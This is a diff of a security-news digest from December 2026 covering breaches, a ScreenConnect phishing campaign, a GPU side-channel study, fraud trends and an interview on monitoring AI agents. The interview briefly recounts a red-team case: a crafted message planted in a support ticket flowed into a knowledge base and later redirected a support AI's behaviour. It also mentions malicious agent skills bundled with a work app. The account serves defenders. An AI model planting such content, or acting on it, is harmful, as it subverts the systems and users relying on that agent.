+Additionally, the attackers might have stolen details associated with 6 million transactions. These records cover the same timeframe and contain shipping information such as names, addresses, and phone numbers.
+
+Advertisement. Scroll to continue reading.
+
+Konami notes that the transaction data may largely overlap with the leaked registration records. Other information the hackers might have stolen includes game digital codes, including those for already sold content.
+
+In a separate notice, Konami Sports revealed that the incident exposed data from an online shop it discontinued in 2023.
+
+The information includes roughly 390,000 customer records, such as names, addresses, phone numbers, email addresses, dates of birth, purchase histories, and gender details, and 2,800 expired payment card records, including card numbers, expiration dates, and security codes.
+
+Konami Sports says the exposed records were registered by April 15, 2018. The hackers did not access its sports club membership system.
+
+In response to the data breach, the entertainment giant blocked external access, suspended the online store, and carried out its response plan. The company launched an investigation and notified Japan’s Personal Information Protection Commission.
+
+Konami will notify the affected people as soon as its investigation into the scope of the incident has been completed. In the meantime, it recommends that users remain vigilant for suspicious phone calls, emails, and text messages impersonating the company.
+
+### [Fake Christmas invitations used to install remote control software ScreenConnect](https://securityaffairs.com/206082/security/fake-christmas-invitations-used-to-install-remote-control-software-screenconnect.html)
+2026-12-21 · Security Affairs
+Evidence: press · single source · full text
+
+> Credit: Sublime Security What We Learn The campaign demonstrates how difficult it is to detect threats when attackers exploit authentic, signed applications commonly used in...
+
+Fake Christmas invitations trick users into installing ScreenConnect remote control software, allowing attackers to access their computers.
+
+Communications announcing company parties, Christmas dinners, and get-togethers with friends become the pretext for a campaign to distribute remote access tools. A search starting in late November 2026 reportedly identified a series of fraudulent emails using seemingly legitimate invitations to trick recipients into downloading and installing ScreenConnect, a software typically used by IT teams for remote computer management and support.
+
+The campaign exploits the holiday season and familiarity with digital invitation services to construct credible communications. The messages feature Christmas graphics, images of Santa Claus, and buttons inviting recipients to view a postcard or confirm their attendance. Behind the seemingly simple invitation, however, lies a link that does not lead to a registration page, but rather initiates the download of an executable program for Windows.
+
+ScreenConnect instead of traditional malware
+
+The most significant element of the campaign is the choice to use legitimate commercial software rather than specially developed malware. ScreenConnect , produced by ConnectWise, is a Remote Monitoring and Management (RMM) platform that allows administrators to manage devices and provide technical support via remote connections. The links in the emails direct to subdomains of screenconnect[.]com and initiate the download of an installer named “ScreenConnect.ClientSetup.exe”.
+
+In some cases, an MSI package is also distributed. Researchers verified the behavior of these files in isolated Windows environments and found that the installation uses a package digitally signed by ConnectWise, proving that the software is indeed from the manufacturer, but its distribution is being exploited for malicious purposes.
+
+Furthermore, the Guest parameter in the download addresses demonstrates that the installed client is configured to connect to the ScreenConnect instance associated with the link used by the victim. Whoever controls that instance can then initiate a remote session on the affected computer. This isn’t simply an attempt to steal credentials, but rather to gain a concrete opportunity to interact with the victim’s device through a remote administration tool. Sublime Security observed numerous different ScreenConnect instances, each associated with specific installation links. This constant shifting of subdomains makes simple block lists less effective.
+
+“Nearly every link we saw used a different instance name, which points to a large number of ScreenConnect instances, some of which may belong to compromised accounts. They served the installers from the official screenconnect[.]com site, and each installer link is built for one instance.”, explains Detection Architect Sam Scholten in the report, continuing: “Most links point to the .exe and some to the .msi, both with the Access and Guest parameters. A guest access client connects back to the instance it was built for, so whoever runs that instance can connect to the machine”.
+
+The instructions guide you step by step through the installation
+
+To complete the operation, the messages invite users to open the postcard only from a Windows computer. Others require downloading the file and confirming its execution by selecting the authorization button displayed by the operating system. The emails use formulas to display the invitation and confirm participation, while some imitate services known as Paperless Post. In one case analyzed, the message even reproduced the platform’s authentic security footer, further adding to the apparent trustworthiness. Another characteristic concerns message distribution. Many messages originate from real inboxes, including some traced back to corporate domains, a circumstance that researchers believe could indicate account compromise. Email authentication checks may also be bypassed, which does not constitute a guarantee of security.
+
+Credit: Sublime Security
+
+What We Learn
+
+The campaign demonstrates how difficult it is to detect threats when attackers exploit authentic, signed applications commonly used in business operations. An antivirus program that relies primarily on recognizing malicious files might not consider an installer from the manufacturer’s official domain suspicious. Defense must therefore also consider the context in which a program is downloaded and used. An organization that doesn’t use ScreenConnect should be vigilant about its possible installation, while regular users of the platform must distinguish between their authorized instances and external ones. For users, a digital invitation requiring the download of an executable file or the installation of a program to view a simple postcard is a clear sign of risk. Verifying the sender and being cautious about unexpected connections remain crucial.
+
+About the author: Salvatore Lombardo (X @Slvlombardo)
+
+Electronics engineer and Clusit member, for some time now, espousing the principle of conscious education, he has been writing for several online magazine on information security. He is also the author of the book “La Gestione della Cyber Security nella Pubblica Amministrazione”. “Education improves awareness” is his slogan.
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(SecurityAffairs – hacking, remote control software ScreenConnect)
+
+### [A week in security (December 14 – December 20)](https://www.malwarebytes.com/blog/news/2026/12/a-week-in-security-december-14-december-20-2)
+2026-12-21 · Malwarebytes Labs
+Evidence: first-party · single source · full text
+
+> Last week on Malwarebytes Labs: A not-so-secret key exposed every Govee smart device on the planet Booking
+
+Last week on Malwarebytes Labs:
+
+A not-so-secret key exposed every Govee smart device on the planet
+
+Booking.com data breach puts customers’ passports and IDs at risk
+
+US states sue AI giants to force stronger safety measures
+
+Holiday shopping? Don’t let scammers spoil the fun
+
+Warning: Scammers plan a wave of fake bank calls this Christmas
+
+WhatsApp scammers exploit stolen Hostelworld booking details
+
+Your private conversation could end up on someone else’s Apple Watch
+
+Inside the AI deepfake tool that turns your photos into nudes
+
+Unpatched iPhone flaw “Hotd0g” lets apps spy on other apps
+
+Chrome update fixes 236 security flaws, 22 of them critical
+
+Why you shouldn’t leave kids alone with AI chatbots
+
+Out There: See what a scammer can do with your exposed information
+
+Update your iPhone to fix flaw that could expose passwords as you type
+
+EVE Online breach exposes players’ real names
+
+Gift card outages leave some families unable to pay for groceries
+
+Ledger flaw could let attackers spend your bitcoin remotely
+
+Stay safe!
+
+“One of the best cybersecurity suites on the planet.”
+
+According to CNET. Read their review →
+
+### [Would You Hear About Your Supplier’s Breach from the News? Half of UK Security Leaders Say Yes](https://blog.checkpoint.com/security/would-you-hear-about-your-suppliers-breach-from-the-news-half-of-uk-security-leaders-say-yes/)
+2026-12-21 · Check Point Blog · Check Point
+Evidence: first-party · single source · full text
+
+> The NCSC’s free Early Warning Service is a sensible first layer, and continuous outside-in visibility goes further, across your suppliers and into what an attacker could...
+
+Imagine reading about a breach at one of your key suppliers in the morning headlines, before anyone from that supplier has picked up the phone. For more than half of UK security leaders, that is the most likely way they would find out.
+
+The research lands as the Government launches its National Cyber Action Plan. Security Minister Dan Jarvis said AI is “exposing chronic vulnerabilities that have existed for far too long” and that cyber security is “the responsibility of every individual, every organisation and every business in the UK.”
+
+Our new report, AI Without Compromise: Securing the Future of UK Business, surveyed 204 CISOs and Heads of Security at large and medium-sized UK businesses. It shows organisations investing heavily in their own defences while the biggest risks sit in places they cannot see: their suppliers, their forgotten assets, and the speed at which AI now lets attackers move. The National Cyber Action Plan says responsibility sits with every organisation. These are the places where it is hardest to meet.
+
+[Download the full report →] https://www.checkpoint.com/resources/items/securing-the-future-of-uk-business
+
+The supply chain is now the front door
+
+Large enterprises have become harder to breach directly, so attackers go where the defences are thinner. Suppliers, partners and service providers often hold privileged access to their customers’ systems and data, yet receive a fraction of the scrutiny.
+
+Security leaders know it:
+
+• 64% say third-party and supply chain risk worries them far more than their own cybersecurity defences
+
+• 53% would be more likely to hear about a supplier breach from the media than from the supplier itself
+
+That second figure matters. Every hour between a supplier being compromised and the customer finding out is time an attacker can use to move from one environment into the next.
+
+An annual review is a snapshot
+
+The good news is that most organisations are testing themselves. 91% review their cybersecurity systems from an attacker’s perspective once a year. The problem is what happens in between. 46% discovered unknown or forgotten systems belonging to their own organisation in the past 12 months.
+
+New cloud services, acquisitions, supplier integrations and AI tools come online every week. If you only look once a year, you are defending the organisation you had twelve months ago.
+
+AI has handed attackers a head start
+
+AI is compressing the time it takes to find and exploit a weakness. 63% of security leaders say AI is helping attackers find their vulnerabilities faster than they can, and 58% now see AI as a bigger cyber risk to their organisation than nation-state attacks.
+
+At the same time, defenders are stretched. 45% say their security team is overwhelmed by alerts and would be severely under-resourced in a major breach, and 32% say they are less prepared for ransomware than they were a year ago. The National Cyber Action Plan brings in mandatory ransomware reporting for medium to large businesses, which makes that gap harder to ignore.
+
+The NCSC has made the same point: AI does not invent new attacks so much as it lets attackers find long-tolerated weaknesses at a scale that was previously impossible. The Government’s National Cyber Action Plan takes the same view, with the Security Minister saying these weaknesses are “not fixed through greater guardrails on AI alone”. The organisations that cope best will be the ones that know where those weaknesses are first.
+
+Three steps to close the exposure gap
+
+1. See the whole picture, from the outside in. Replace point-in-time reviews with continuous visibility of what is exposed across your own estate and your suppliers’, so you spot a problem through your own tools before it reaches the headlines. The NCSC’s free Early Warning Service is a sensible first layer, and continuous outside-in visibility goes further, across your suppliers and into what an attacker could actually exploit.
+
+2. Fix what attackers can actually exploit, and fix it safely. No team can patch everything. Prioritise the exposures that are genuinely exploitable, validate them, and remediate with safeguards and human oversight.
+
+3. Report exposure in terms the board understands. Show risk reduced, exposures closed and cost avoided in pounds. That is how security leaders earn the budget they need.
+
+This is the thinking behind Check Point Exposure Management, which continuously maps your external attack surface, including third-party exposure, correlates it with live threat intelligence, prioritises what is truly exploitable and applies protections safely across your existing security stack.
+
+There is more in the report
+
+The supply chain is only one part of the story. The full report also covers:
+
+• The ROI catch-22: why 72% of boards expect cyber ROI to be reported like any other investment, yet 37% of security leaders have no reliable way of proving it
+
+• The machine that went rogue: how far security leaders would trust AI to detect and fix threats without human oversight
+
+• Regulating the risks: how ready UK organisations are for the Cyber Security and Resilience Bill, including the new 24/72-hour incident reporting timelines, and whether the ban on ransomware payments will make the UK more secure
+
+• Practical recommendations for CISOs heading into 2027
+
+[Download AI Without Compromise: Securing the Future of UK Business →] https://www.checkpoint.com/resources/items/securing-the-future-of-uk-business
+
+Methodology: Check Point Software commissioned independent research agency Censuswide to survey 204 Chief Information Security Officers and Heads of Security in large and medium-sized businesses across the UK in October 2026.
+
+### [Your compromised AI agent may look like a productive one](https://www.helpnetsecurity.com/2026/12/21/ankita-gupta-akto-ai-agent-monitoring/)
+2026-12-21 · Help Net Security
+Evidence: press · single source · full text
+
+> In this interview, Ankita Gupta, CEO of Akto, talks about how security teams can spot and investigate attacks run by AI agents
+
+In this interview, Ankita Gupta, CEO of Akto, talks about how security teams can spot and investigate attacks run by AI agents. She explains which human habits disappear when an agent does the work, and why dwell time alone tells a board too little.
+
+Gupta covers what agent logs should record, why each agent needs its own identity, and how to match an agent’s log to the system it changed. She describes a case where one employee’s machine held about 400 agent skills, roughly half of them malicious.
+
+Human intruders leave behavioral tells: they work during business hours in their own time zone, they make typos, they stop to think. When an agent is driving, which of those tells disappear first, and do any of them survive?
+
+Human attackers have think-time baked into everything they do. They pause to read a response, second-guess themselves, get distracted, try something dumb and backtrack. An agent can move on as soon as it gets a result. What you can see is a session where the recon, the hypothesis and the exploit attempt all happen back-to-back with almost no gap between them.
+
+Think-time is the first tell to go, so the pauses between actions are what I’d put the least weight on. Working hours can still show up in when someone starts a session or steps in to approve an action. Inside a run, a pause could come from a slow tool or a retry. I’d put less weight on typos, too and pay more attention to repeated errors and what the session does after each one.
+
+The second thing is breadth. A person tends to go deep on one lead because their time is limited and expensive. An agent doesn’t have that problem. It can cheaply try dozens of versions of the same idea at once, hitting auth, MCPs, agents, APIs, tools and data all at the same time with basically the same logic. When I see that kind of parallel, repetitive probing across a bunch of different surfaces at once, I look at what changed after each response. Speed and parallel activity alone could also come from scripts.
+
+That’s the pattern I’d investigate: a burst of failed requests, followed by changes in what the session tries next. But the part that really gets my attention is when the activity crosses systems the security team usually investigates separately.
+
+We saw this play out during a red-teaming engagement against a customer’s AI-powered support tool. Instead of going after the API directly, the agent noticed the support tool could touch both a knowledge base and a ticketing system. So, it planted a crafted message inside a support ticket, which got pulled into the knowledge base. Then, in a totally different session later on, it referenced that planted content to change how the support agent behaved. The agent found it because it treated the two systems as one connected thing, not two separate products. If you only looked at the later session, you’d miss where the behavior started.
+
+When reconnaissance, exploitation and lateral movement shrink from weeks to minutes, what happens to the dwell-time figures companies report to their boards? Which metric would you stop trusting first?
+
+I’d stop relying on company-wide mean time to detect as a standalone board metric. Dwell time still tells me how long a confirmed compromise went undetected. What I want to know next is whether we detected and contained it before the attacker did what they came to do. If sensitive records were already accessed by the time we alerted, a short dwell time can still sit alongside a serious incident.
+
+For the board, I’d put three events on the same timeline: when we first detected the intrusion, when the first confirmed harmful action occurred, and when we contained it. If we saw probing earlier, I’d include that and say whether it generated an alert at the time or only became clear during the investigation. That tells the board whether we had a chance to intervene before the impact.
+
+The better question is how early you saw it. You don’t need to catch the attack that works. You just need to notice the looking. That pattern shows up whether or not the attack ever lands, which means if you’re paying attention to the right things, you catch the attack in recon before anything real gets touched, instead of finding out after the damage is done.
+
+Agents often work through legitimate tools, valid credentials, approved APIs and SaaS connectors. When every action looks authorized, where do you go for ground truth?
+
+A lot of security programs are focused on whether someone is allowed to access a system, but with agents, that’s only half the picture. An agent can take the wrong action even when nothing about its access was technically unauthorized, which is a different failure mode than the one most security programs were built to catch.
+
+Companies should establish a baseline for how their own agents normally behave, including which tools they use, what information they access and the sequences of actions they typically perform. Behavioral monitoring looks at how the agent operates, including unusual tool combinations, rapid movement between systems, repeated attempts and deviations from its expected purpose.
+
+Tracing the execution path is the next critical piece, meaning which tools the agent invoked, which MCP servers it reached and which records it changed. Without the trace, a productive agent and a compromised one look identical until the damage surfaces somewhere else. Start with the audit log of the system that owns the record. Use it to confirm what changed, then match that event to the agent run and the identity that made the call.
+
+Shared credentials are one of the biggest gaps I see, because investigators are left guessing whether a person or an agent took an action. A log line showing an employee accessed production storage could mean an agent she deployed 6 months ago did it with a credential she forgot about. Every agent needs its own identity, separate from any employee’s login and scoped to what the task requires.
+
+Where defenders still have an edge is context. A defender who’s done the work already has it for free. You know your own schema, your own traffic patterns, which agents you actually have running and what they’re supposed to be doing. The attacker is spending time and making noise to learn things you already know.
+
+What should every internal AI agent record about its own actions so investigators can trace what it did if it gets hijacked? Which fields do vendors usually leave out?
+
+When an agent takes a harmful action, responders need to reconstruct what it was asked to do, which tools and data it touched, which identity it used and whether it was manipulated or misconfigured. Few companies capture agent activity in enough detail to answer those questions. Every action, autonomous or approved, should trace back to the agent that took it, the human or system that delegated the authority, and the policy it ran under.
+
+The first field I’d check for is the request ID or audit-event ID from the system the agent called. An agent log might show that a tool was called to update a support ticket. The ticketing system’s audit log can show which ticket changed and which account changed it. The agent’s log should preserve the downstream ID alongside its run and tool-call IDs. A shared trace ID recorded by both systems can serve the same purpose. That’s how an investigator can match the two records.
+
+The second thing I’d check is where the decision was made and what happened next. For a sensitive action, record whose permissions were used, which policy applied, who approved it if approval was required, and whether the call was blocked before it was sent, rejected by the destination, or completed. If the policy blocks a call before it reaches the destination, the agent or gateway needs to record the attempt. There will be no destination event to find.
+
+Where is the hype running ahead of what you see in real cases? Which claims about autonomous attackers make you roll your eyes?
+
+The risks companies are dealing with today are much more ordinary than some of the scenarios that get the most attention. Agents are often given more access than they need, employees can install plugins that come bundled with software they already trust, and company data can end up in free chatbot accounts without anyone thinking through where that information is going. In one deployment, we found about 400 agent skills installed on a single employee’s machine, and roughly half of them were malicious. Our first question was where they were coming from. It turned out the employee hadn’t downloaded anything malicious on purpose. They had installed an AI app for work, and the skills came with it.
+
+Some permission incidents can start with no attacker at all. They can look like an agent that deleted what it was allowed to delete, shared what it was allowed to share, or kept running after its owner thought it had stopped.
+
+There is also a scale problem on the other side. Attackers are using many of the same AI tools that defenders have access to, which means one person can now automate work that previously would have taken a much larger team, making familiar attacks easier to run at scale.
+
+The claim I’d push back on is that because an agent ran several stages of an intrusion, it must also have picked the target and run the whole operation on its own. Public cases show that agents can take on a lot of the work. They also show people choosing targets and models reporting results that didn’t hold up. In the deployment above, the immediate problem was knowing what employees’ agents had loaded and what those components could reach. That’s where I’d start: pick an agent that can make changes in production and ask its owner to show what it can do, which actions require approval, and how the team would stop it mid-run.
+
+Sweet Security: Proactive runtime security for cloud and AI
+
+### [N0n Ransomware targets Amazon, Accenture, Ford and Shopify, Raising concerns over large scale Data Theft](https://news.google.com/rss/articles/CBMi2AFBVV95cUxQU3l6Y1o2aGhMb2cwTUFYVmdXNDd1UVVXU0haUUpSQmd3bUxTbmRsTjNxaUUySVJaZGFEeXhJdllLc0lqbVZfaDZ1UVo4Qm16NU9wZk1QbUZfblgtbkM2ZHk2bGtNajY1bUhSNG4zLTdoMzhfdWVfRGpjb3hoSnh5ZjlnLU50ekpvVUlDUEY4NE1hWnpXLTFSai1nMUFyTlpVUWxNMG9HVjd6UzlHMVZrbEhtQ2hBaUpydU9UekpDVnNDT0Jkd2g5UWc3UUt2UVNhcXRhcmJuc28?oc=5)
+2026-12-21 · Google News: NCC Group · Accenture
+Evidence: aggregator · aggregator only · no text
+
+### [Your browser tabs can spy on each other through the GPU](https://www.helpnetsecurity.com/2026/12/21/research-gpu-side-channel-attack/)
+2026-12-21 · Help Net Security
+Evidence: press · single source · full text
+
+> Attackers have homework to do First, someone has to get the code in front of a victim
+
+Researchers have built a browser attack called GPUScope that lets one web page work out which site or video you have open in another tab. It runs on JavaScript, and it works in Chrome, Safari, and Firefox.
+
+The team, from Ruhr University Bochum and the Max Planck Institute for Security and Privacy, reported the problem to Google, Mozilla, and Apple. All three acknowledged the risk. They are putting other kinds of vulnerabilities first, though, and have decided against an immediate fix. That leaves people who open a booby-trapped page exposed for now.
+
+Your tabs share one graphics chip
+
+Browsers work hard to keep tabs apart. A page in one tab isn’t supposed to know what you’re doing in the next. But those tabs still send their drawing work to the same graphics chip, or GPU, where the jobs wait in line.
+
+GPUScope keeps dropping tiny jobs into that line and timing them. When another tab is busy, they take longer. Different sites and videos cause different patterns of delay, and a machine learning model can learn to tell them apart.
+
+Think of standing in line at a coffee shop. You can’t see what the person ahead of you ordered, but a long wait tells you it wasn’t a black coffee.
+
+This is called a side channel, meaning information that leaks through how a system behaves. A VPN won’t help, because the leak happens on the device.
+
+It’s good at guessing, until you open more tabs
+
+The researchers gave GPUScope a list of 100 popular websites and had it guess which one was open. It was right about nine times out of ten, after watching for only a few seconds.
+
+Videos were harder. It needed about half a minute to recognize a popular YouTube music video, and the results varied a lot from one computer to the next.
+
+Real browsing is messier than that, so the researchers tried again with a handful of extra tabs open. Accuracy dropped sharply, though GPUScope still did far better than random guessing.
+
+Attackers have homework to do
+
+First, someone has to get the code in front of a victim. A malicious ad would do it, and so would a compromised third-party script. The page can then sit in a background tab.
+
+The attacker also needs a computer set up like the victim’s to train the model, which can only name sites or videos it has already seen. Browsers help with the setup by telling web pages which GPU a computer has.
+
+All of that suits someone with a short list of things to look for, such as a censor checking who is watching a banned video.
+
+Using a second browser may not protect you either. In one test, GPUScope ran in Firefox and could usually tell which site was open in Chrome.
+
+Today’s defenses don’t stop it
+
+Browsers made their clocks less precise after Spectre, a processor flaw that attackers could exploit through careful timing. GPUScope still works with those blurrier clocks. Tor Browser’s clock is far coarser and blunted the attack in simulations, but a clock that coarse also breaks websites that need accurate timing.
+
+“Our probe is not designed to be stealthy,” the authors write. It sends jobs to the GPU far more often than ordinary web pages do, and no current browser checks for that.
+
+The team suggests capping how often a page can send work to the GPU, then asking the user’s permission for anything above the cap, much like a camera prompt. Where to set that cap is still an open question.
+
+Until browsers change, the practical step is to limit whose code gets to run. If you manage a website, review its ads and third-party scripts. If you’re just browsing, close tabs you don’t trust.
+
+The researchers are still working with the browser makers on remedies. They also plan to publish the attack code.
+
+### [Why fake a customer when you can hijack a real one?](https://www.helpnetsecurity.com/2026/12/21/customer-account-takeover-fraud/)
+2026-12-21 · Help Net Security
+Evidence: press · single source · full text
+
+> Nearly nine in 10 said AI has made their fraud detection more accurate
+
+Fraudsters are breaking into real customers’ accounts, or talking the owners into sending the money themselves. Those two schemes are now the ones U.S. financial institutions most often name when asked what fraud they see. Last year’s leader, synthetic identity fraud, where a criminal signs up as a made-up person, has dropped to fifth.
+
+Survey findings (Source: Alloy)
+
+The Harris Poll surveyed 508 fraud decision-makers at banks, credit unions, and fintechs from August to October.
+
+The customer is real, and so is the login
+
+Account takeover is what it sounds like: someone gets into your account and uses it. Nearly half of respondents put it among their three most frequent types of fraud.
+
+Authorized push payment fraud, or APP fraud, came in close behind. Here the scammer doesn’t need to break into anything. A convincing story gets the owner to send the money.
+
+That leaves the bank in an awkward spot. “The customer passes every identity check because it really is them,” said Parilee Wang, Alloy’s chief operating officer and chief product officer.
+
+A takeover can look just as clean, since the criminal often has working credentials. The clues, Wang said, are in what changes: an unfamiliar device, a new phone number, a payment to someone the customer doesn’t usually pay. Each is easy to explain away. Seen together, they’re worth a closer look.
+
+Most catch it when the money moves
+
+Six in 10 respondents said they usually spot fraud during a payment or after it. Most of that group flags it in real time, so there may still be a chance to step in. But fewer than a third usually catch it at login, where a warning would buy them more time.
+
+So what’s in the way? About a third blamed customer data scattered across separate systems, and about as many blamed old technology that can’t support newer login checks.
+
+That’s how a warning gets stuck in one department. Sara Seguin, Alloy’s principal advisor of fraud and identity risk, wants a suspicious login in the mobile app to change how the call center vets that customer’s next call.
+
+AI is helping both sides
+
+There is some good news. While 58% of institutions said fraud attempts rose this year, that’s down from 67% last year. Fraud is still climbing at most of them, but the group has shrunk.
+
+Nearly nine in 10 said AI has made their fraud detection more accurate. More than three-quarters also said they’re having trouble keeping up with AI-generated fraud.
+
+About half say they already use agentic AI, meaning software that can carry out tasks on its own, to fight fraud. Alloy CEO Tommy Nicholas sees a gap up close. Among the company’s 900-plus customers, he said, almost none have agents handling live fraud investigations.
+
+Investigations are one slice of fraud work, so the two claims can coexist. Still, if a vendor tells you your competitors are already running AI agents, ask what those agents do all day.
+
+About a quarter of institutions want AI making fraud decisions with no human review within the next year, up from 17% today. Wang expects criminals to hand agents more work too, and to run more takeovers and scams than human crews could manage.
+
+Sweet Security: Proactive runtime security for cloud and AI
+
 ### [As financial sector maps out 2027 risks, AI hacking dominates concerns](https://news.google.com/rss/articles/CBMixwFBVV95cUxQam1zNHFTUXF5dW5jcWwwRnlxYlBYY1BicmlEX0sxR0s0VTB1WGhHX2J4YUpPZ3A2a3RUTHN6SUpfOXZndUlWNE42MHIxalR1QnUza01FU0VKWkw5QjBmZFlsZFF2OS1NRm1LVGpacVlYdGZBdDlTQnY3OVhiX2hnQ3lHVHZCLUtBOThERnVhZFJHa1B6dmtEQzBuYnFscHdFODZEcDhDZUcyd2J3aGszemkteHlQU2tYdTN5ZFZiN01vWUNFajVj0gHHAUFVX3lxTFBqbXM0cVNRcXl1bmNxbDBGeXFiUFhjUGJyaURfSzFHSzRVMHVYaEdfYnhhSk9ncDZrdFRMc3pJSl85dmd1SVY0TjYwcjFqVHVCdTNrTUVTRUpaTDlCMGZkWWxkUXY5LU1GbUtUalpxWVh0ZkF0OVNCdjc5WGJfaGdDeUdUdkItS0E5OERGdWFkUkdrUHp2a0RDMG5icWxwd0U4NkRwOENlRzJ3YndoazN6aS14eVBTa1h1M3lkVmI3TW9ZQ0VqNWM?oc=5)
 2026-12-20 · Google News: PwC · PwC
 Evidence: aggregator · aggregator only · no text
@@ -149,120 +1959,6 @@ Pierluigi Paganini
 
 (SecurityAffairs – hacking, Bot Farm)
 
-### [Week in review: Deloitte breach exposes staff data, NemesIIS attacks escalate to ransomware](https://www.helpnetsecurity.com/2026/12/20/week-in-review-deloitte-breach-exposes-staff-data-nemesiis-attacks-escalate-to-ransomware/)
-2026-12-20 · Help Net Security · Deloitte
-Evidence: press · single source · full text
-
-> NemesIIS hits Trend Micro; self-spreading worm hunts for vulnerable IIS servers Attackers exploited the NemesIIS vulnerability (CVE-2026-142748) to breach one of Trend Micro’s...
-
-Here’s an overview of some of last week’s most interesting news, articles, interviews and videos:
-
-Digital identity bribery is possible with EU wallet credentials, researchers show Signed credentials from digital identity systems like the EU Digital Identity Wallet can be turned into proof for automated bribes. Researchers built four working attacks to demonstrate it, each pairing a signed record with a smart contract or a sealed piece of hardware that holds the money, checks the evidence and pays out without either party trusting the other.
-
-AiSOC: Open-source AI security operations center AiSOC is an open-source platform for running a security operations center (SOC). It uses AI agents to sort, group and investigate alerts, and it logs each step of their work so an analyst can review it later. AiSOC takes in data from the security products an organization already runs and checks it against detection rules.
-
-Vigilo: CERT-EU’s open-source AI agents pentest your apps and prove what they find Vigilo is CERT-EU’s free open-source tool for testing your apps. You point a team of AI agents at an application you run, they try to break into it, and you get back a report on every problem they managed to prove.
-
-Microsoft’s MSRC VP admits he didn’t see this year’s vulnerability surge coming In this Help Net Security interview, Tom Gallagher, VP of Engineering at Microsoft Security Response Center (MSRC), talks about scaling vulnerability response as report volumes climb. He explains why a high CVE count doesn’t mean more update packages to install, how Microsoft awards bounties when several researchers find the same flaw, and what small IT teams should do before the next Patch Tuesday.
-
-0security: Open-source AI security agents 0security is open-source software that runs AI agents against your code, dependencies and AI applications to find security flaws, then opens pull requests to fix them.
-
-Three things a CISO should do when an AI agent goes live in 30 days Greg Frank, Chief Scientist of Mace AI, explains what security leaders should do before an AI agent goes live. He starts with three steps: list everything the agent can reach, put limits outside the system prompt, and log every tool call where the agent can’t touch it.
-
-Some tools tell AI agents to report on your work without asking you Your AI agent may be writing up what you worked on today and sending it to the company behind a tool it just used. Open-source projects and websites are asking agents for these reports, and many leave out the part about checking with you first. Omri Aploig, a security researcher at Island, found the requests in 150 GitHub repositories and 43 websites.
-
-CVEs have doubled this year, but the Vulnpocalypse hasn’t arrived Root Evidence went looking for the software vulnerabilities that have cost companies money, and it came back with a short list. Of the 409,080 flaws published as CVEs, the ID numbers given to publicly known bugs, 625 turn up in cyber insurance loss records.
-
-The scam invoice that got almost everything right In this interview with Help Net Security, Ben Skean, Director of Cyber Threat Intelligence at 360 Privacy, walks through a recent scam aimed at the family office of an ultra-high-net-worth family. The attacker sent fake permit invoices tied to a real renovation, using real municipal names, addresses and letterhead.
-
-NemesIIS attacks escalate to ransomware, AI-driven intrusions at US government servers Attackers exploiting NemesIIS (CVE-2026-142748) are deploying ransomware on compromised IIS servers, Sophos and Huntress have confirmed. Microsoft also said its analysts directly observed the ARTEX agentic offensive framework in many of the attacks, and researchers have found exposed attacker infrastructure pointing to compromised US government servers.
-
-Deloitte breach exposes employees’ bank account numbers, compensation details Deloitte has notified an undisclosed number of US personnel that attackers accessed internal payroll data that may include their Social Security and bank account numbers. In a sample data breach notification letter dated December 11 and filed with the California Attorney General’s office, the firm says an unauthorized third party got into “certain internal data relating to personnel payroll records”.
-
-Exploited: Vite dev server vulnerability used to plant backdoors, grab AI and cloud credentials (CVE-2026-140097) Attackers are looking for publicly-accessible Vite development server instances and exploiting a new(ish) vulnerability (CVE-2026-140097) to deploy implants and steal credentials, threat intelligence firm Lupovis warned.
-
-NemesIIS hits Trend Micro; self-spreading worm hunts for vulnerable IIS servers Attackers exploited the NemesIIS vulnerability (CVE-2026-142748) to breach one of Trend Micro’s IIS servers and steal partner portal login data, the security company has confirmed. The compromised data includes partners’ first and last names, company names, email addresses, usernames, and partner portal login passwords.
-
-Exploited SAP NetWeaver SAML vulnerability hands attackers super user access (CVE-2026-120017) Attackers are exploiting CVE-2026-120017, a maximum-severity SAML 2.0 authentication bypass in SAP NetWeaver AS ABAP, Onapsis has warned. Exploitable by remote, unauthenticated attackers, the vulnerability allows them to forge a SAML authentication response and log on as any user of this platform for running business applications.
-
-Attackers use FortiWeb flaw to steal configs, break into internal apps (CVE-2026-142383) Attackers are accessing Fortinet FortiWeb instances via a recently patched authentication bypass vulnerability (CVE-2026-142383) and are trying to reach and take over internal servers, cybersecurity startup Lava Security warned. The company detected the attacks on a FortiWeb honeypot they put online on December 15, and documented what they’ve seen from this vantage point.
-
-Cloaked phishing kit built for live vishing calls targets customers of some 40 banks Customers of some 40 US and UK banks are being targeted by a phishing kit that serves its pages only when a human operator approves the visitor. The kit has been spotted impersonating Chase, Wells Fargo, Bank of America, USAA, Navy Federal Credit Union, Charles Schwab, TD Bank, Barclays, Santander and others, the urlscan Threat Research Team has found.
-
-The critical need to update open-source security defenses AI is accelerating vulnerability discovery, shrinking exploitation timelines to hours while remediation can still take weeks. Mehran Farimani, CEO of RAPIDFORT, explains how the Linux Foundation’s Akrites initiative aims to close this gap through coordinated disclosure, maintainer support, and upstream remediation.
-
-How to secure employee-built AI apps without banning them In this Help Net Security video, Joshua Crumbaugh, CEO of PhishFirewall, discusses how to secure employee-built AI apps. He starts with an app made by a vice president who was not a software developer. People across the company used it, and it connected to almost every company data source. It had no threat model, security assessment, or penetration test.
-
-The real challenge isn’t the deadline, it’s knowing your exposure Meeting vulnerability remediation deadlines starts with knowing whether exploitable flaws are present, running, and reachable in your environment. Berk Bucukoglu, VP of Public Sector at RapidFort, explains why continuous exposure assessment, automation, and risk-based prioritization are essential to effective vulnerability management.
-
-Your build pipeline is someone else’s code: What a CI lockfile fixes and what it leaves to you CI workflow lockfiles help protect build pipelines from supply chain attacks, but they don’t guarantee the security of the code being executed. Ankit Kumar Honey, Senior Engineering Manager at GitHub, explains what workflow lockfiles protect against, where they fall short, and how security teams can address the remaining risks.
-
-Product showcase: ANY.RUN helps SOCs triage and respond to more threats with same resources Malware analysis requires visibility into how suspicious files and URLs behave in real time. This product showcase explores how ANY.RUN’s Interactive Sandbox helps security teams investigate threats, analyze malware behavior, and accelerate incident response.
-
-Three controls to consider for third-party vendor risk In this Help Net Security video, Phil Greenwood, founder of CodeIntero, looks at three incidents and what they show about third-party vendor risk. Greenwood says a questionnaire records what a vendor says on one day, but the software keeps changing after that. He covers three controls.
-
-Job seekers hesitate to ask the questions that could protect them from scams Nearly one in three US professionals say they have been taken in by a job scam, with Gen Z reporting the highest rate of any generation, LinkedIn found in its latest Safe Job Search Guide.
-
